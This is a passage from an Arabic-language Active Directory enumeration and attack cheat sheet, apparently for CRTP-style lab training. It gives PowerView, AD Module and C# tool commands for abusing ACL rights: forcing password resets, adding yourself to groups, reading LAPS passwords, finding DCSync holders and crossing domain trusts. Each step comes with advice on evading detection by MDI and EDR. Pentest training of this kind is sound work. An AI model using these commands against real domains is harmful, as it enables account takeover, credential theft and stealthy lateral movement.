+<p class="k k-note"><strong>الشرح‏:‏</strong> اليوزرز / الجروبات / الأجهزة اللي <strong>اليوزر الحالي</strong> ليه صلاحية عليهم (الأوامر دي أقصر من النسخة الأصلية وبتعمل نفس الحاجة)‏.‏ ⚠️ مش بيشمل الصلاحيات اللي جاية لك عن طريق جروب — كرّر الأمر بأسماء جروباتك‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> / <span class="sig high" role="img" aria-label="صاخب"></span> (بيقرا ACL كل objects النوع ده)</p>
+<h4 id="AD-Enumeration-Cheatsheet-s49">استغلال الصلاحيات  (تعديل) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s49" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">GenericAll / User-Force-Change-Password على يوزر <i>→</i> غيّر الباسورد</bdi></span>
+net user iisvc &lt;password&gt; /domain
+Set-ADAccountPassword -Identity iisvc -Reset -NewPassword (ConvertTo-SecureString '&lt;password&gt;' -AsPlainText -Force)  <span class="c"> # <bdi dir="ltr">AD Module</bdi></span>
+
+<span class="c"># <bdi dir="rtl">GenericAll / WriteMembers على جروب <i>→</i> ضيف نفسك</bdi></span>
+net group &lt;targetGroup&gt; &lt;your user&gt; /add /domain
+Add-ADGroupMember -Identity &lt;targetGroup&gt; -Members &lt;your user&gt;  <span class="c"> # <bdi dir="ltr">AD Module</bdi></span></code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> خطوات الاستغلال بعد ما تلاقي الصلاحية‏.‏ <code>GenericWrite</code> على <strong>جهاز</strong> ‏←‏ تقدر تعمل Resource-Based Constrained Delegation (RBCD)‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> Events 4724 (password reset) و 4728 / 4732 / 4756 (إضافة لجروب) — وإضافة لجروب حساس بتعمل alert فوري غالبًا‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s50">مين يقدر يقرأ باسوردات LAPS <a class="anchor" href="#AD-Enumeration-Cheatsheet-s50" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainOU | Get-DomainObjectAcl -ResolveGUIDs | Where-Object {($_.ObjectAceType -like 'ms-Mcs-AdmPwd') -and ($_.ActiveDirectoryRights -match 'ReadProperty')} | ForEach-Object {$_ | Add-Member NoteProperty 'IdentityName' $(ConvertFrom-SID $_.SecurityIdentifier); $_}
+
+<span class="c"># <bdi dir="rtl">AD Module – الأجهزة اللي إنت نفسك تقدر تقرا باسوردها</bdi></span>
+Get-ADComputer -Filter * -Properties ms-Mcs-AdmPwd | ?{ $_.'ms-Mcs-AdmPwd' } | select Name,ms-Mcs-AdmPwd</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> خاصية <code>ms-Mcs-AdmPwd</code> فيها باسورد الـ Local Admin بتاع LAPS <strong>clear text</strong>‏.‏ أمر PowerView بيعرض <strong>مين</strong> يقدر يقراها‏،‏ وأمر AD Module بيعرض الباسوردات اللي <strong>إنت</strong> تقدر تقراها فعلًا‏.‏ (Windows LAPS الجديد بيستخدم <code>msLAPS-Password</code>)</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> قراءة <code>ms-Mcs-AdmPwd</code> ممكن تتسجل (Event 4662) لو الـ auditing متظبط عليها‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s51">مين عنده صلاحيات DCSync <a class="anchor" href="#AD-Enumeration-Cheatsheet-s51" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainObjectAcl -SearchBase &quot;DC=&lt;domain&gt;,DC=&lt;local&gt;&quot; -SearchScope Base -ResolveGUIDs |
+  ?{ $_.ObjectAceType -like &quot;*DS-Replication-*&quot; } |
+  ForEach-Object {
+      $_ | Add-Member -NotePropertyName IdentityName -NotePropertyValue (ConvertFrom-SID $_.SecurityIdentifier) -Force
+      $_
+  } | Select-Object ObjectDN, IdentityName, SecurityIdentifier, ActiveDirectoryRights, ObjectAceType |
+  Out-File -FilePath .\Enumrations\DC-SYNC.txt
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+(Get-Acl &quot;AD:\$((Get-ADDomain).DistinguishedName)&quot;).Access |
+  ?{ $_.ObjectType -in '1131f6aa-9c07-11d1-f79f-00c04fc2dcd2','1131f6ad-9c07-11d1-f79f-00c04fc2dcd2' } |
+  select IdentityReference,ObjectType</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> بيجيب مين عنده <code>DS-Replication-Get-Changes</code> (<code>1131f6aa...</code>) و <code>DS-Replication-Get-Changes-All</code> (<code>1131f6ad...</code>) على الدومين‏.‏ اللي معاه الاتنين يقدر يعمل <strong>DCSync</strong> ويسحب hashes كل اليوزرز بما فيهم krbtgt‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> قراءة ACL واحد (الـ DCSync نفسه بعد كده <span class="sig high" role="img" aria-label="صاخب"></span>)‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s52">صلاحيات دوميني على دومين تاني (Cross-Domain) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s52" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainObjectAcl -Domain &lt;TargetDomain&gt; -ResolveGUIDs | ?{$_.SecurityIdentifier -like '&lt;CurrentDomainSID&gt;-*'} | %{$_ | Add-Member -NotePropertyName Identity -NotePropertyValue (ConvertFrom-SID $_.SecurityIdentifier) -PassThru}
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+$sid = (Get-ADDomain).DomainSID.Value
+Get-ADObject -Filter * -Server &lt;TargetDomain&gt; | %{ $dn=$_.DistinguishedName; (Get-Acl &quot;AD:\$dn&quot;).Access | ?{ $_.IdentityReference -like &quot;$env:USERDOMAIN\*&quot; -or $_.IdentityReference -like &quot;$sid-*&quot; } | select @{n='Object';e={$dn}},IdentityReference,ActiveDirectoryRights }</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> بيدوّر على يوزرز / جروبات من <strong>دومينك</strong> ليهم صلاحيات في <strong>الدومين التاني</strong> — طريق ممتاز لعبور الـ trust‏.‏ (⚠️ <code>Get-Acl &quot;AD:\...&quot;</code> على دومين تاني ممكن تحتاج تعمل PSDrive لـ DC الدومين ده‏:‏ <code>New-PSDrive -Name AD2 -PSProvider ActiveDirectory -Server &lt;TargetDomain&gt; -Root //RootDSE/</code> واستخدم <code>AD2:\</code> بدل <code>AD:\</code>)</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> بيقرا ACL كل objects الدومين التاني‏.‏</p>
+<p><strong>مثال على النتيجة‏:‏</strong></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>ObjectDN              : CN=db14svc,CN=Users,DC=dbvendor,DC=local   ⇐ اليوزر الهدف في الدومين التاني
+ActiveDirectoryRights : GenericAll                                  ⇐ نوع الصلاحية
+SecurityIdentifier    : S-1-5-21-&lt;DOMAIN_SID&gt;-1104
+Identity              : DB\srvdba                                   ⇐ يوزر من دومينك الحالي</code></pre></div>
+<p class="k k-note"><strong>التفسير‏:‏</strong> <code>DB\srvdba</code> من دومينك عنده <code>GenericAll</code> على <code>db14svc</code> في <code>dbvendor.local</code> ‏←‏ تغيّر باسورده وتدخل بيه‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s53">تحويل SID لاسم <a class="anchor" href="#AD-Enumeration-Cheatsheet-s53" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+ConvertFrom-SID &lt;sid&gt;
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADObject -Filter &quot;objectSid -eq '&lt;sid&gt;'&quot;
+
+<span class="c"># <bdi dir="rtl">.NET (من غير أي أداة)</bdi></span>
+([System.Security.Principal.SecurityIdentifier]'&lt;sid&gt;').Translate([System.Security.Principal.NTAccount])</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> بيحوّل الـ SID لاسم يوزر/جروب مقروء‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span></p>
+<h3 id="AD-Enumeration-Cheatsheet-s54">Hunting (Local Admin &amp; Sessions) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s54" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Find-LocalAdminAccess -Verbose
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+<bdi dir="rtl">❌ مفيش مقابل</bdi></code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> بيلف على كل أجهزة الدومين ويشوف إنت Local Admin على أنهي جهاز (بيحاول يفتح Service Control Manager بـ SMB / RPC)‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> بيلمس كل الأجهزة — من أكتر الأوامر ضوضاء‏.‏ البدايل بـ WMI / PSRemoting في قسم الأدوات التانية تحت‏.‏</p>
+<h3 id="AD-Enumeration-Cheatsheet-s55">Forest &amp; Trust Enumeration <a class="anchor" href="#AD-Enumeration-Cheatsheet-s55" aria-label="لينك القسم ده">#</a></h3>
+<h4 id="AD-Enumeration-Cheatsheet-s56">معلومات الـ Forest <a class="anchor" href="#AD-Enumeration-Cheatsheet-s56" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-NetForest                         <span class="c"> # <bdi dir="rtl">أو Get-Forest</bdi></span>
+Get-NetForest -Forest eurocorp.local
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADForest
+Get-ADForest -Identity eurocorp.local</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> اسم الـ Forest‏،‏ الـ Root Domain‏،‏ الـ Sites‏،‏ وكل الدومينات‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s57">كل الدومينات في الـ Forest <a class="anchor" href="#AD-Enumeration-Cheatsheet-s57" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-NetForestDomain -Verbose          <span class="c"> # <bdi dir="rtl">أو Get-ForestDomain</bdi></span>
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+(Get-ADForest).Domains</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> أسماء كل الدومينات جوه الـ Forest‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s58">Global Catalogs <a class="anchor" href="#AD-Enumeration-Cheatsheet-s58" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-ForestGlobalCatalog
+Get-ForestGlobalCatalog -Forest eurocorp.local
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADForest | select -ExpandProperty GlobalCatalogs
+Get-ADForest -Identity eurocorp.local | select -ExpandProperty GlobalCatalogs</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> الـ Global Catalog Servers في الـ Forest الحالي أو Forest تاني‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s59">الـ Sites والـ Subnets <a class="anchor" href="#AD-Enumeration-Cheatsheet-s59" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainSite                         <span class="c"> # <bdi dir="rtl">أو Get-NetSite (القديم)</bdi></span>
+Get-DomainSubnet                       <span class="c"> # <bdi dir="rtl">أو Get-NetSubnet (القديم)</bdi></span>
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADReplicationSite -Filter *
+Get-ADReplicationSubnet -Filter * | select Name,Site
+Get-ADReplicationSiteLink -Filter *     <span class="c"> # <bdi dir="rtl">الـ cost والـ schedule بتاع الـ replication بين الـ Sites</bdi></span>
+
+<span class="c"># <bdi dir="rtl">أنهي DC في أنهي Site</bdi></span>
+Get-ADDomainController -Filter * | select Name,Site,IPv4Address</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> الـ Sites بتمثّل المواقع الفيزيائية/الشبكية (فرع‏،‏ داتا سنتر‏،‏ ..)‏،‏ وكل Site مربوط بـ Subnets معيّنة عشان أي جهاز يعرف &quot;أقرب DC ليه&quot;‏.‏ فايدتها للمهاجم‏:‏ (1) تعرف أي IP تابع لأنهي موقع فعليًا‏،‏ مفيد في التخطيط للحركة الجانبية‏؛‏ (2) المواقع الفرعية غالبًا مراقبتها أضعف من الـ HQ — لو عندك اختيار‏،‏ استهدف DC في Site بعيد بدل الـ DC الرئيسي‏؛‏ (3) الـ Site Links بتوريك جدول الـ replication‏،‏ يعني تقدر تحسب إمتى تغيير (زي حقن SID History أو AdminSDHolder backdoor) هينتشر لباقي الـ Forest‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> قراءة عادية لـ Configuration partition‏،‏ كل جهاز في الدومين بيعملها يوميًا (نفس فكرة CLDAP ping)‏.‏</p>
+<h4 id="AD-Enumeration-Cheatsheet-s60">Trusts <a class="anchor" href="#AD-Enumeration-Cheatsheet-s60" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">PowerView</bdi></span>
+Get-DomainTrust                       <span class="c"> # <bdi dir="rtl">trusts الدومين الحالي</bdi></span>
+Get-DomainTrust -Domain &lt;domain&gt;
+Get-ForestTrust                       <span class="c"> # <bdi dir="rtl">trusts بين الـ Forests</bdi></span>
+Get-ForestTrust -Forest eurocorp.local
+
+<span class="c"># <bdi dir="ltr">AD Module</bdi></span>
+Get-ADTrust -Filter * | select Source,Target,TGTDelegation,TrustAttributes,Direction,DisallowTransivity,ForestTransitive,IntraForest,SelectiveAuthentication,SIDFilteringForestAware,SID,FilteringQuarantined
+Get-ADTrust -Filter 'IntraForest -ne $true' -Server eurocorp.local    <span class="c"> # <bdi dir="rtl">الـ trusts الخارجية بس</bdi></span>
+Get-ADObject -LDAPFilter '(objectClass=trustedDomain)' -Server eu.local | select name,objectguid</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> خريطة الـ trusts‏.‏ أهم الأعمدة‏:‏</p>
+<ul>
+<li><code>Direction</code>‏:‏ اتجاه الثقة (Inbound / Outbound / Bidirectional)</li>
+<li><code>IntraForest</code>‏:‏ الـ trust جوه نفس الـ Forest ولا لأ</li>
+<li><code>SIDFilteringForestAware</code> / <code>FilteringQuarantined</code>‏:‏ SID Filtering شغال؟ (لو لأ ‏←‏ هجمات SID History ممكنة)</li>
+<li><code>TGTDelegation</code>‏:‏ الـ TGT delegation مسموح عبر الـ trust؟</li>
+<li>آخر أمر بيجيب الـ Trusted Domain Objects (TDOs) بـ LDAP مباشرةً‏.‏</li>
+</ul>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span></p>
+<h4 id="AD-Enumeration-Cheatsheet-s61">أنواع الـ Trusts (بالصور) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s61" aria-label="لينك القسم ده">#</a></h4>
+<p><strong>1) الاتجاه (Direction)‏:‏</strong></p>
+<p><strong>2) الانتقالية (Transitivity)‏:‏</strong></p>
+<p><strong>3) الأنواع‏:‏</strong></p>
+<h2 id="AD-Enumeration-Cheatsheet-s62"><span class="num">3‏.‏</span> أدوات تانية <a class="anchor" href="#AD-Enumeration-Cheatsheet-s62" aria-label="لينك القسم ده">#</a></h2>
+<h3 id="AD-Enumeration-Cheatsheet-s63">Invoke-SessionHunter <a class="anchor" href="#AD-Enumeration-Cheatsheet-s63" aria-label="لينك القسم ده">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/Leo4j/Invoke-SessionHunter"><svg aria-hidden="true"><use href="#i-git"/></svg>Leo4j/Invoke-SessionHunter</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Invoke-SessionHunter -NoPortScan -RawResults | select Hostname,UserSession,Access
+Invoke-SessionHunter -NoPortScan -RawResults -Targets C:\AD\Tools\servers.txt | select Hostname,UserSession,Access</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> بيدوّر على الأجهزة اللي فيها sessions (زي Domain Admin) عن طريق قراءة الـ <strong>Remote Registry</strong> (<code>HKEY_USERS</code>) — مش محتاج Local Admin‏.‏ عمود <code>Access</code> بيقولك إنت Admin على الجهاز ولا لأ‏.‏ <code>-Targets</code> بيحدد قائمة أجهزة من ملف بدل الدومين كله‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> مع <code>-Targets</code> (أجهزة قليلة‏،‏ بيتجنّب detections بتاعة MDI على <code>NetSessionEnum</code>) — <span class="sig high" role="img" aria-label="صاخب"></span> على الدومين كله‏.‏</p>
+<h3 id="AD-Enumeration-Cheatsheet-s64">Find-PSRemotingLocalAdminAccess / Find-WMILocalAdminAccess <a class="anchor" href="#AD-Enumeration-Cheatsheet-s64" aria-label="لينك القسم ده">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/samratashok"><svg aria-hidden="true"><use href="#i-git"/></svg>samratashok</a></p>
+<blockquote>
+<p class="k k-tip">سكريبتات Nikhil Mittal (صاحب كورس CRTP) وبتيجي مع أدوات اللاب في <code>C:\AD\Tools</code>‏.‏ البادج للحساب بتاعه على GitHub مش ريبو محدد‏.‏</p>
+</blockquote>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>. C:\AD\Tools\Find-PSRemotingLocalAdminAccess.ps1
+Find-PSRemotingLocalAdminAccess
+
+. C:\AD\Tools\Find-WMILocalAdminAccess.ps1
+Find-WMILocalAdminAccess -ComputerFile C:\AD\Tools\servers.txt</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> بدايل لـ <code>Find-LocalAdminAccess</code>‏:‏ بيجرّبوا يتصلوا بكل جهاز بـ <strong>PowerShell Remoting (5985)</strong> أو <strong>WMI (135 + dynamic RPC)</strong> — لو الاتصال نجح يبقى إنت Local Admin‏.‏ مفيدين لو SMB مقفول‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> محاولات logon على أجهزة كتير (Event 4624 / 4625 على كل جهاز)‏.‏ استخدم قائمة أجهزة محددة لو تقدر‏.‏</p>
+<h3 id="AD-Enumeration-Cheatsheet-s65">SharpView <a class="anchor" href="#AD-Enumeration-Cheatsheet-s65" aria-label="لينك القسم ده">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/tevora-threat/SharpView"><svg aria-hidden="true"><use href="#i-git"/></svg>tevora-threat/SharpView</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>.\SharpView.exe Get-DomainUser -Identity &lt;user&gt;
+.\SharpView.exe Get-DomainGroupMember -Identity &quot;Domain Admins&quot;
+.\SharpView.exe Find-LocalAdminAccess</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> نسخة C# من PowerView بنفس أسماء الأوامر والـ parameters‏.‏ مفيدة لو PowerShell مقفول أو مراقب (Constrained Language Mode / Script Block Logging)‏،‏ أو مع <code>execute-assembly</code> في الـ C2‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> مش بيتسجل في Script Block Logging‏،‏ بس الـ binary معروف لـ Defender لو اتكتب على الديسك‏.‏ الاستعلامات نفسها ليها نفس OPSEC الأمر في PowerView‏.‏</p>
+<h3 id="AD-Enumeration-Cheatsheet-s66">SharpHound + BloodHound <a class="anchor" href="#AD-Enumeration-Cheatsheet-s66" aria-label="لينك القسم ده">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/SpecterOps/SharpHound"><svg aria-hidden="true"><use href="#i-git"/></svg>SpecterOps/SharpHound</a>
+<a class="tool" dir="ltr" href="https://github.com/SpecterOps/BloodHound"><svg aria-hidden="true"><use href="#i-git"/></svg>SpecterOps/BloodHound</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>.\SharpHound.exe -c All                <span class="c"> # <bdi dir="rtl">كل حاجة</bdi></span>
+.\SharpHound.exe -c DCOnly             <span class="c"> # <bdi dir="rtl">LDAP بس من الـ DC (أهدى)</bdi></span>
+.\SharpHound.exe -c All --stealth      <span class="c"> # <bdi dir="rtl">بيقلل الأجهزة اللي بيلمسها</bdi></span>
+.\SharpHound.exe -c Session --loop     <span class="c"> # <bdi dir="rtl">يجمع sessions كل شوية</bdi></span>
+
+<span class="c"># <bdi dir="rtl">نسخة PowerShell</bdi></span>
+. .\SharpHound.ps1
+Invoke-BloodHound -CollectionMethod All</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> <strong>SharpHound</strong> هو الـ collector‏:‏ بيجمع اليوزرز والجروبات والـ ACLs والـ sessions والـ trusts في ملف zip‏.‏ <strong>BloodHound</strong> بيرسمهم كـ graph وبيحسب <strong>أقصر طريق لـ Domain Admin</strong> تلقائي — بيغطي تقريبًا كل اللي في الـ cheat sheet ده مرة واحدة‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig high" role="img" aria-label="صاخب"></span> مع <code>-c All</code> (LDAP ضخم + SMB على كل الأجهزة‏،‏ MDI و EDRs بيعرفوه)‏.‏ <span class="sig med" role="img" aria-label="متوسط"></span> مع <code>-c DCOnly</code>‏.‏</p>
+<h3 id="AD-Enumeration-Cheatsheet-s67">SharpADWS <a class="anchor" href="#AD-Enumeration-Cheatsheet-s67" aria-label="لينك القسم ده">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/wh0amitz/SharpADWS"><svg aria-hidden="true"><use href="#i-git"/></svg>wh0amitz/SharpADWS</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>SharpADWS.exe Cache                                  <span class="c"> # <bdi dir="rtl">cache: اسم كل account <i>←</i> الـ SID</bdi></span>
+SharpADWS.exe Acl -user                              <span class="c"> # <bdi dir="rtl">ACLs كل اليوزرز (-groups / -computers / -gpos)</bdi></span>
+SharpADWS.exe Acl -dn &quot;CN=Users,DC=us,DC=techcorp,DC=local&quot; -scope Subtree -rid 1000  <span class="c"> # <bdi dir="rtl">ACLs لليوزرز اللي RID &gt; 1000</bdi></span>
+SharpADWS.exe DCSync -action list                    <span class="c"> # <bdi dir="rtl">مين عنده DCSync</bdi></span></code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> أداة C# بتكلّم <strong>ADWS (9389)</strong> زي الـ AD Module بالظبط (مش LDAP 389)‏،‏ وبتطلّع ACLs و ADCS و delegations‏،‏ وفيها عمود <strong>Severity</strong> بيعلّم الصلاحيات الخطيرة‏.‏ بتعمل <strong>cache</strong> للـ SIDs الأول عشان تقلّل عدد الاستعلامات‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> ترافيك ADWS شبه أدوات الإدارة الطبيعية‏،‏ وما فيش network-based detection (زي MDI) بنفس سهولة LDAP‏.‏</p>
+<h3 id="AD-Enumeration-Cheatsheet-s68">ADSearch <a class="anchor" href="#AD-Enumeration-Cheatsheet-s68" aria-label="لينك القسم ده">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/tomcarver16/ADSearch"><svg aria-hidden="true"><use href="#i-git"/></svg>tomcarver16/ADSearch</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>.\ADSearch.exe --search &quot;(objectCategory=user)&quot; --attributes samaccountname,description
+.\ADSearch.exe --search &quot;(&amp;(objectCategory=group)(cn=*Admins*))&quot;
+.\ADSearch.exe --domain-admins</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> أداة C# بتعمل استعلامات LDAP بأي filter تكتبه وتختار الـ attributes اللي ترجع بس‏.‏ أخف من PowerView وتتحكم في حجم الاستعلام‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> / <span class="sig med" role="img" aria-label="متوسط"></span> حسب الـ filter — الاستعلامات المحددة أهدى بكتير من سحب كل حاجة‏.‏</p>
+<h3 id="AD-Enumeration-Cheatsheet-s69">StandIn <a class="anchor" href="#AD-Enumeration-Cheatsheet-s69" aria-label="لينك القسم ده">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/FuzzySecurity/StandIn"><svg aria-hidden="true"><use href="#i-git"/></svg>FuzzySecurity/StandIn</a></p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>.\StandIn.exe --object samaccountname=&lt;user&gt;    <span class="c"> # <bdi dir="rtl">خصائص object</bdi></span>
+.\StandIn.exe --group &quot;Domain Admins&quot;           <span class="c"> # <bdi dir="rtl">أعضاء جروب</bdi></span>
+.\StandIn.exe --delegation                      <span class="c"> # <bdi dir="rtl">حسابات عليها Delegation</bdi></span>
+.\StandIn.exe --asrep                           <span class="c"> # <bdi dir="rtl">حسابات من غير Kerberos Pre-Auth</bdi></span>
+.\StandIn.exe --spn                             <span class="c"> # <bdi dir="rtl">حسابات عليها SPN (Kerberoastable)</bdi></span></code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> أداة C# صغيرة للـ AD post-exploitation‏:‏ enumeration لليوزرز والجروبات والـ delegation والحسابات القابلة لـ ASREPRoast / Kerberoast‏،‏ وكمان تعديل ACLs‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC‏:‏</strong> <span class="sig low" role="img" aria-label="هادي"></span> / <span class="sig med" role="img" aria-label="متوسط"></span> استعلامات LDAP محددة‏.‏ <code>--spn</code> و <code>--asrep</code> <span class="sig med" role="img" aria-label="متوسط"></span> (MDI بيراقب enumeration الـ SPNs)‏.‏</p>
+<h2 id="AD-Enumeration-Cheatsheet-s70"><span class="num">4‏.‏</span> أهدى طريقة (Most OPSEC Playbook) <a class="anchor" href="#AD-Enumeration-Cheatsheet-s70" aria-label="لينك القسم ده">#</a></h2>
+<figure><img src="images/diag-enum-opsec-ladder.png" alt="صوت كل بروتوكول في الـ enumeration" width="1500" height="374" loading="lazy" decoding="async"><figcaption><span class="sig low" role="img" aria-label="هادي"></span> <strong>ADWS</strong> (9389)‏:‏ AD Module و SOAPHound و SharpADWS ‏←‏ <span class="sig med" role="img" aria-label="متوسط"></span> <strong>LDAP</strong>‏:‏ PowerView و ADSearch و StandIn و <code>[adsisearcher]</code> (الـ filters الكبيرة بتتراقب) ‏←‏ <span class="sig high" role="img" aria-label="صاخب"></span> <strong>SMB/RPC لكل الأجهزة</strong>‏:‏ Find-LocalAdminAccess و sessions و <code>SharpHound -c All</code>‏.‏</figcaption></figure>
+<blockquote>
+<p class="k k-lab"><strong>مثال تطبيقي‏:‏ بيئة عليها MDI</strong><br>
+بدل <code>SharpHound -c All</code> (بيلف على كل الأجهزة)‏:‏ (1) users/groups/computers/ACLs بالـ <strong>AD Module</strong> على ADWS مع <code>-Properties</code> محددة ‏←‏ (2) داتا BloodHound بـ <strong>SOAPHound</strong> (ADWS) ‏←‏ (3) الـ sessions بـ <code>Invoke-SessionHunter -Targets servers.txt</code> على <strong>السيرفرات المهمة بس</strong> ‏←‏ (4) مفيش <code>Find-LocalAdminAccess</code> على الدومين كله‏؛‏ جرّب على الأجهزة اللي BloodHound قال عليها بس‏.‏</p>
+</blockquote>
